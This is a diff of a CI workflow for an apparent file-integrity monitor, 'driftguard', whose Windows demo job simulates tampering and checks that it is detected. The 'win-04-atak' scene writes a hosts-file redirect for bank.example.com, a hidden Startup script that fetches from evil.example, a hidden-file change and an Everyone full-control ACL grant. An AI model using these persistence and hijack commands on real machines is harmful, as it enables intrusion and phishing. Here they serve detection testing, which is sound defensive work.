@@ -8,9 +8,9 @@ jobs:
       fail-fast: false
       matrix:
         os: [ubuntu-latest, windows-latest]
-        python: ["3.9", "3.11", "3.13"]
+        python: ["3.10", "3.12", "3.13"]
         include:
-          # Python 3.8 is no longer offered on ubuntu-latest; keep it covered on Windows.
+          # Older Pythons are not offered on ubuntu-latest any more; keep 3.8 covered on Windows.
           - os: windows-latest
             python: "3.8"
     steps:
@@ -21,7 +21,7 @@ jobs:
       - run: python -m unittest discover -s tests -t . -v
 
   windows-smoke:
-    name: Windows end-to-end (pip install + real System32 files)
+    name: Windows end-to-end (pip install + real system files)
     runs-on: windows-latest
     steps:
       - uses: actions/checkout@v4
@@ -29,16 +29,49 @@ jobs:
         with:
           python-version: "3.12"
       - run: pip install .
-      - name: init / check / tamper on drivers\etc
+      - name: Demo run (default config, scheduled task, attacks, Event Log)
         shell: pwsh
+        env:
+          PYTHONIOENCODING: utf-8
         run: |
-          $etc = "$env:SystemRoot\System32\drivers\etc"
-          $dg = @("-p", $etc, "--db", "$env:RUNNER_TEMP\b.json", "--key", "$env:RUNNER_TEMP\k")
-          driftguard genkey @dg
-          driftguard init @dg --color always
-          driftguard check @dg --color always
+          $ErrorActionPreference = "Continue"
+          [Console]::OutputEncoding = [Text.Encoding]::UTF8
+          function Scene($name) { Write-Host "### SCENE $name" }
+          function Run($cmd) { Write-Host "PS C:\> $cmd"; Invoke-Expression $cmd; Write-Host "" }
+          $data = "$env:ProgramData\Driftguard"
+          New-Item -ItemType Directory -Force $data | Out-Null
+          # Demo scope: drivers\etc, PowerShell, Startup and one System32 subfolder (full System32 is slow on CI).
+          (Get-Content examples\windows\driftguard.conf) -replace '^    %SystemRoot%\\System32$', '    %SystemRoot%\System32\drivers\etc' `
+            -replace '^    %SystemRoot%\\SysWOW64$', '    %SystemRoot%\System32\WindowsPowerShell' | Set-Content "$data\driftguard.conf"
+
+          Scene "win-01-instalacja"
+          Run "driftguard genkey --color always"
+          Run "driftguard init --color always"
+          Scene "win-02-status"
+          Run "driftguard status --color always"
+          Scene "win-03-czysto"
+          Run "driftguard check --color always; `"exit code: `$LASTEXITCODE`""
           if ($LASTEXITCODE -ne 0) { throw "expected clean check" }
-          Add-Content "$etc\hosts" "`n6.6.6.6 bank.example.com"
-          driftguard check @dg --color always
-          if ($LASTEXITCODE -ne 1) { throw "expected exit 1 after modifying hosts" }
-          driftguard status @dg --color always
+
+          Scene "win-04-atak"
+          Run "Add-Content `"`$env:SystemRoot\System32\drivers\etc\hosts`" '6.6.6.6  bank.example.com'"
+          Run "Set-Content `"`$env:ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\updater.cmd`" 'powershell -w hidden -c iwr evil.example'"
+          Run "attrib +h `"`$env:SystemRoot\System32\drivers\etc\networks`""
+          Run "icacls `"`$env:SystemRoot\System32\drivers\etc\protocol`" /grant `"*S-1-1-0:F`" | Out-Null"
+          Run "driftguard check --color always; `"exit code: `$LASTEXITCODE`""
+          if ($LASTEXITCODE -ne 1) { throw "expected exit 1" }
+
+          Scene "win-05-eventlog"
+          Run "Get-WinEvent -FilterHashtable @{LogName='Application'; ProviderName='Driftguard'} -MaxEvents 1 | Format-List TimeCreated, Id, LevelDisplayName, Message"
+
+          Scene "win-06-tamper"
+          Run "python -c `"import json,os; p=os.path.expandvars('%ProgramData%/Driftguard/baseline.json'); d=json.load(open(p)); d['host']='x'; json.dump(d, open(p,'w'))`""
+          Run "driftguard check --color always; `"exit code: `$LASTEXITCODE`""
+          if ($LASTEXITCODE -ne 3) { throw "expected exit 3" }
+
+          Scene "win-07-task"
+          Remove-Item "$data\key", "$data\baseline.json" -Force
+          Run "powershell -ExecutionPolicy Bypass -File examples\windows\install-task.ps1 -IntervalMinutes 60"
+          Run "Get-ScheduledTask -TaskName 'Driftguard check' | Select-Object TaskName, State, @{n='RunAs';e={`$_.Principal.UserId}} | Format-Table -AutoSize"
+          Run "Get-ScheduledTask -TaskName 'Driftguard check' | Get-ScheduledTaskInfo | Select-Object NextRunTime | Format-List"
+          Scene "end"
